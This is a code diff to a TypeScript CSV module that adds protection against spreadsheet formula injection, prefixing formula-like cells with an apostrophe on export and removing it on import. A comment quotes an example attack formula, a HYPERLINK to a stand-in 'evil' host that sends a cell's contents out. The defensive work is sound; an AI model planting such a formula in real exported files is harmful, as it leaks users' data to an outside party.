@@ -56,11 +56,32 @@ export function parseCsv(text: string): string[][] {
   if (sawAny) { row.push(field); rows.push(row); }
 
   // Drop fully-empty trailing rows (e.g. trailing newline).
-  return rows.filter((r) => !(r.length === 1 && r[0].trim() === ''));
+  return rows
+    .filter((r) => !(r.length === 1 && r[0].trim() === ''))
+    .map((r) => r.map(restoreFormulaGuard));
+}
+
+/**
+ * Spreadsheets run a cell that starts with = + - @ (or a tab/CR before one) as
+ * a formula, so an exported note like =HYPERLINK("https://evil/?"&A2) would
+ * run when the file is opened. Such cells get a leading apostrophe, which Excel
+ * and Sheets show as plain text; plain numbers (-5, +1.5) are left alone, and
+ * the import strips the apostrophe again. Security review B5.
+ */
+const FORMULA_START = /^[=+\-@\t\r]/;
+const PLAIN_NUMBER = /^[+-]?\d+(?:\.\d+)?$/;
+
+export function neutralizeFormula(s: string): string {
+  return FORMULA_START.test(s) && !PLAIN_NUMBER.test(s) ? `'${s}` : s;
+}
+
+/** Undo neutralizeFormula on import. */
+export function restoreFormulaGuard(s: string): string {
+  return /^'[=+\-@\t\r]/.test(s) ? s.slice(1) : s;
 }
 
 export function csvField(v: string): string {
-  const s = v == null ? '' : String(v);
+  const s = neutralizeFormula(v == null ? '' : String(v));
   return /[",\n\r]/.test(s) ? '"' + s.replace(/"/g, '""') + '"' : s;
 }
 
